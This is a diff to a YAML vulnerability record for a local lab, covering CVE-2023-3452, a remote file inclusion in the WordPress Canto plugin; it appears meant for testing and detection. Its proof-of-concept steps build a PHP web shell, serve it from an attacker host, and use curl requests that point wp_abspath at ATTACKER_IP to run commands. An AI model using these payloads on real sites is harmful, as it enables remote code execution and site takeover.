@@ -13,7 +13,6 @@ info:
     - canto
   type: CVE
   cve: CVE-2023-3452
-  cwe: CWE-98
   cvss:
     score: 9.8
     severity: critical
@@ -27,20 +26,22 @@ info:
     - wordpress
     - plugin
     - canto
-
-owasp:
-  - "A03:2021 - Injection"
+  references:
+    - "https://nvd.nist.gov/vuln/detail/CVE-2023-3452"
+    - "https://www.exploit-db.com/exploits/51826"
+    - "https://www.wordfence.com/threat-intel/vulnerabilities/wordpress-plugins/canto/canto-304-unauthenticated-remote-file-inclusion"
+    - "https://github.com/leoanggal1/CVE-2023-3452-PoC"
+    - "https://patchstack.com/database/wordpress/plugin/canto/vulnerability/wordpress-canto-plugin-3-0-4-unauthenticated-remote-file-inclusion-vulnerability"
 
 vulnerabilities:
   - id: rfi-rce
     name: "Unauthenticated RFI via wp_abspath parameter"
+    cwe: CWE-98
     endpoint: /wp-content/plugins/canto/includes/lib/download.php
     method: GET
     param: wp_abspath
-    authentication:
-      type: none
-      required: false
-
+    location: query
+    auth_required: false
     request: |
       GET /wp-content/plugins/canto/includes/lib/download.php?wp_abspath=http://ATTACKER_IP:PORT HTTP/1.1
       Host: {{target}}:8022
@@ -97,18 +98,11 @@ impact: |
   - Defacement or backdoor installation
   - CVSS 9.8 Critical - Network accessible, no privileges required
 
-remedy: |
-  1. Update Canto plugin to version 3.0.5 or later
-  2. Disable allow_url_include in php.ini (allow_url_include = Off)
-  3. Remove the Canto plugin if not actively used
-  4. Implement WAF rules to block RFI patterns in URL parameters
-
-references:
-  - "https://nvd.nist.gov/vuln/detail/CVE-2023-3452"
-  - "https://www.exploit-db.com/exploits/51826"
-  - "https://www.wordfence.com/threat-intel/vulnerabilities/wordpress-plugins/canto/canto-304-unauthenticated-remote-file-inclusion"
-  - "https://github.com/leoanggal1/CVE-2023-3452-PoC"
-  - "https://patchstack.com/database/wordpress/plugin/canto/vulnerability/wordpress-canto-plugin-3-0-4-unauthenticated-remote-file-inclusion-vulnerability"
+remediation:
+  - "Update Canto plugin to version 3.0.5 or later"
+  - "Disable allow_url_include in php.ini (allow_url_include = Off)"
+  - "Remove the Canto plugin if not actively used"
+  - "Implement WAF rules to block RFI patterns in URL parameters"
 
 poc:
   nuclei:
@@ -119,16 +113,9 @@ poc:
     - "3. Activate Canto plugin in wp-admin"
     - "4. Start attacker server: mkdir -p /tmp/wp-admin && echo '<?php system($_GET[\"cmd\"]); ?>' > /tmp/wp-admin/admin.php && cd /tmp && python3 -m http.server 9090"
     - "5. Trigger RFI: curl 'http://localhost:8022/wp-content/plugins/canto/includes/lib/download.php?wp_abspath=http://HOST_IP:9090&cmd=id'"
-  curl_examples:
     - "Check vulnerable endpoint exists: curl -s -o /dev/null -w \"%{http_code}\" http://localhost:8022/wp-content/plugins/canto/includes/lib/download.php"
     - "Trigger RFI with command execution: curl -s \"http://localhost:8022/wp-content/plugins/canto/includes/lib/download.php?wp_abspath=http://ATTACKER_IP:9090&cmd=id\""
 
 providers:
   docker-compose:
     path: "docker-compose.yaml"
-    port: 8022
-
-metadata:
-  created: "2026-02-17"
-  updated: "2026-02-17"
-  version: "1.0.0"
